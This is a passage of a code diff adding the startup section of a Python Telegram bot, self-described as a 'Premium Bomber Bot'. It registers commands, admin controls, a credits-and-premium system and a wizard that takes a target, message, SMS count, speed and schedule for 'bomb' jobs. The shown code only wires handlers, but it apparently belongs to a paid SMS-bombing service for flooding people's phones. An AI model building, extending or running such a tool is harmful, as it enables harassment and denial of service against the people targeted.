+        app.add_handler(CommandHandler("balance", balance_command))
+        app.add_handler(CommandHandler("redeem", redeem_command))
+        app.add_handler(CommandHandler("addkey", addkey_command))
+        app.add_handler(CommandHandler("addcredits", addcredits_command))
+        app.add_handler(CommandHandler("history", history_command))
+        app.add_handler(CommandHandler("cancel", cancel_job_command))
+        app.add_handler(CommandHandler("addfb", add_firebase_command))
+        app.add_handler(CommandHandler("deletefb", delete_firebase_command))
+        app.add_handler(CommandHandler("broadcast", broadcast_command))
+        app.add_handler(CommandHandler("bomb", quick_bomb))
+
+        # Callback queries
+        app.add_handler(CallbackQueryHandler(callback_handler, pattern="^(devices|stats|fb_logs|manage_fb|fb_delete_.+|fb_test_.+|job_cancel_.+|job_stop_.+|back_main|add_fb|balance|history|redeem_key|gen_key|status|admin_panel|admin_users|admin_premium|admin_add_admin|admin_remove_admin|admin_add_credit|admin_remove_credit|admin_add_premium|admin_remove_premium|admin_ban|admin_unban|admin_bcast_all|admin_bcast_admins|admin_protect|admin_unprotect|admin_add_fj|admin_remove_fj|fj_remove_.+)$"))
+        app.add_handler(CallbackQueryHandler(fj_check_callback, pattern="^fj_check$"))
+        app.add_handler(CallbackQueryHandler(bomb_wizard_start, pattern="^bomb_wizard$"))
+
+        logger.info("Premium Bomber Bot started successfully with premium emojis!")
+        app.run_polling(drop_pending_updates=True)
+
+    except Exception as e:
+        if "_Updater__polling_cleanup_cb" in str(e):
+            logger.warning("Modern Application API failed, falling back to legacy Updater+Dispatcher.")
+            from telegram.ext import Updater
+            updater = Updater(token=TOKEN)
+            BOT = updater.bot
+            set_bot(BOT)
+            dp = updater.dispatcher
+
+            def async_wrapper(async_func):
+                @functools.wraps(async_func)
+                def wrapper(update, context):
+                    asyncio.run(async_func(update, context))
+                return wrapper
+
+            # Fallback conversation
+            conv_handler_fallback = ConversationHandler(
+                entry_points=[
+                    CallbackQueryHandler(async_wrapper(bomb_wizard_start), pattern="^bomb_wizard$"),
+                    CommandHandler("bomb", async_wrapper(bomb_wizard_start)),
+                    MessageHandler(filters.Regex('^.*Launch Bomb.*$'), async_wrapper(bomb_wizard_start)),
+                ],
+                states={
+                    TARGET: [MessageHandler(filters.TEXT & ~filters.COMMAND, async_wrapper(bomb_target))],
+                    MESSAGE: [MessageHandler(filters.TEXT & ~filters.COMMAND, async_wrapper(bomb_message))],
+                    SMS_COUNT: [MessageHandler(filters.TEXT & ~filters.COMMAND, async_wrapper(bomb_sms_count))],
+                    SPEED: [CallbackQueryHandler(async_wrapper(bomb_speed), pattern="^speed_(slow|medium|fast|lightning)$")],
+                    SCHEDULE: [
+                        CallbackQueryHandler(async_wrapper(bomb_now), pattern="^bomb_now$"),
+                        CallbackQueryHandler(async_wrapper(bomb_schedule_btn), pattern="^bomb_schedule_btn$"),
+                        MessageHandler(filters.TEXT & ~filters.COMMAND, async_wrapper(bomb_schedule)),
+                    ],
+                },
+                fallbacks=[CommandHandler("cancel", async_wrapper(cancel_conversation))],
+                allow_reentry=True,
+            )
+            dp.add_handler(conv_handler_fallback)
+
+            dp.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, async_wrapper(button_handler)))
+
+            dp.add_handler(CommandHandler("start", async_wrapper(start)))
+            dp.add_handler(CommandHandler("ping", async_wrapper(ping)))
+            dp.add_handler(CommandHandler("balance", async_wrapper(balance_command)))
+            dp.add_handler(CommandHandler("redeem", async_wrapper(redeem_command)))
+            dp.add_handler(CommandHandler("addkey", async_wrapper(addkey_command)))
+            dp.add_handler(CommandHandler("addcredits", async_wrapper(addcredits_command)))
+            dp.add_handler(CommandHandler("history", async_wrapper(history_command)))
+            dp.add_handler(CommandHandler("cancel", async_wrapper(cancel_job_command)))
+            dp.add_handler(CommandHandler("addfb", async_wrapper(add_firebase_command)))
+            dp.add_handler(CommandHandler("deletefb", async_wrapper(delete_firebase_command)))
+            dp.add_handler(CommandHandler("broadcast", async_wrapper(broadcast_command)))
+            dp.add_handler(CommandHandler("bomb", async_wrapper(quick_bomb)))
+
+            dp.add_handler(CallbackQueryHandler(async_wrapper(callback_handler), pattern="^(devices|stats|fb_logs|manage_fb|fb_delete_.+|fb_test_.+|job_cancel_.+|job_stop_.+|back_main|add_fb|balance|history|redeem_key|gen_key|status|admin_panel|admin_users|admin_premium|admin_add_admin|admin_remove_admin|admin_add_credit|admin_remove_credit|admin_add_premium|admin_remove_premium|admin_ban|admin_unban|admin_bcast_all|admin_bcast_admins|admin_protect|admin_unprotect|admin_add_fj|admin_remove_fj|fj_remove_.+)$"))
+            dp.add_handler(CallbackQueryHandler(async_wrapper(fj_check_callback), pattern="^fj_check$"))
+            dp.add_handler(CallbackQueryHandler(async_wrapper(bomb_wizard_start), pattern="^bomb_wizard$"))
+
+            logger.info("Premium Bomber Bot started (Legacy Updater).")
+            updater.start_polling(drop_pending_updates=True)
+            updater.idle()
+        else:
+            logger.error(f"❌ Failed to start the bot: {e}")
+            print(f"\n❌ ERROR: {e}")
+            print("Please check your token, internet connection, and that the required packages are installed.")
+            sys.exit(1)
+
+if __name__ == "__main__":
+    main()
